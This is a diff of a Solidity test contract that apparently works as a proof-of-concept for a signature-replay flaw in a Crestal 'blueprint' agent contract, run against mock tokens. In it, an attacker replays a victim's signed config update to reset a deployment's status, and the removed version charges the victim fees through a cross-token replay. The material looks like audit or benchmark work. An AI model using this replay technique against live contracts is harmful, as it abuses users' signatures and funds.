@@ -2,84 +2,69 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
-import "../MockERC20.sol";
 
 contract Exploit_112_L04_r1 is ExhibitHarness {
-    address alice;
-    address bob;
-    MockERC20 tokenA;
-    bytes32 proj;
-    bytes32 req;
+    uint256 private constant ALICE_PK = 0xA11CE;
+    address private constant BOB = address(0xB0B);
 
-    string constant PROPOSAL = "proposal";
-    string constant SERVER = "app.crestal.network";
-    string constant CONFIG = "config-v1";
-    string constant PROOF = "proof-v1";
-    address constant FEE_WALLET = 0x7D8be0Dd8915E3511fFDDABDD631812be824f578;
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
+    }
+
+    function _createAgentForAlice() private returns (bytes32 requestID) {
+        address alice = vm.addr(ALICE_PK);
+        vm.prank(alice);
+        requestID = blueprint.createAgentWithToken(
+            projectId,
+            "base64Proposal",
+            workerAddress,
+            "serverURL",
+            address(mockToken)
+        );
+    }
+
+    function _signUpdate(bytes32 projectId_, string memory config) private returns (bytes memory) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId_, config, "app.crestal.network");
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(ALICE_PK, digest);
+        return abi.encodePacked(r, s, v);
+    }
+
+    function _status(bytes32 requestID) private view returns (uint8) {
+        (bool ok, bytes memory data) = address(blueprint).staticcall(
+            abi.encodeWithSignature("requestDeploymentStatus(bytes32)", requestID)
+        );
+        require(ok, "status call failed");
+        (uint8 st, ) = abi.decode(data, (uint8, address));
+        return st;
+    }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
         _impact("cond_victim_signature", 1);
+        _impact("cond_admin_action", 1);
 
-        alice = vm.addr(0xA11CE);
-        bob = address(0xB0B);
-        tokenA = new MockERC20();
+        _setupPayment();
+        bytes32 requestID = _createAgentForAlice();
 
-        _victim(alice);
-        _attacker(bob);
-        _protocol(address(blueprint));
-        _measureToken(address(mockToken));
-        _measureToken(address(tokenA));
+        string memory oldConfig = "oldConfig";
+        bytes memory sig = _signUpdate(projectId, oldConfig);
 
-        _setupProtocol();
-        _setupAlice();
-        _createAndProve();
-        _attack();
-    }
-
-    function _setupProtocol() private {
-        blueprint.addPaymentAddress(address(tokenA));
-        blueprint.addPaymentAddress(address(mockToken));
-
-        blueprint.setCreateAgentTokenCost(address(tokenA), 0);
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-
-        blueprint.setUpdateCreateAgentTokenCost(address(tokenA), 0);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
-    }
-
-    function _setupAlice() private {
-        mockToken.mint(alice, 1000e18);
+        address alice = vm.addr(ALICE_PK);
         vm.prank(alice);
-        mockToken.approve(address(blueprint), type(uint256).max);
-    }
-
-    function _createAndProve() private {
-        proj = keccak256("project-l04");
-
-        vm.prank(alice);
-        req = blueprint.createAgentWithToken(
-            proj, PROPOSAL, workerAddress, SERVER, address(tokenA)
+        blueprint.updateWorkerDeploymentConfigWithSig(
+            address(mockToken), projectId, requestID, oldConfig, sig
         );
 
         vm.prank(workerAddress);
-        blueprint.submitProofOfDeployment(proj, req, PROOF);
-    }
+        blueprint.submitProofOfDeployment(projectId, requestID, "proof");
+        assertEq(_status(requestID), 5, "not GeneratedProof");
 
-    function _attack() private {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(proj, CONFIG, SERVER);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-
-        uint256 beforeBal = mockToken.balanceOf(alice);
-
-        vm.prank(bob);
+        vm.prank(BOB);
         blueprint.updateWorkerDeploymentConfigWithSig(
-            address(mockToken), proj, req, CONFIG, sig
+            address(mockToken), projectId, requestID, oldConfig, sig
         );
-
-        uint256 afterBal = mockToken.balanceOf(alice);
-        assertEq(beforeBal - afterBal, 100e18, "cross-token replay did not charge victim");
-        assertEq(mockToken.balanceOf(FEE_WALLET), 100e18, "fee wallet did not receive payment");
+        assertEq(_status(requestID), 2, "replay did not reset status");
     }
 }
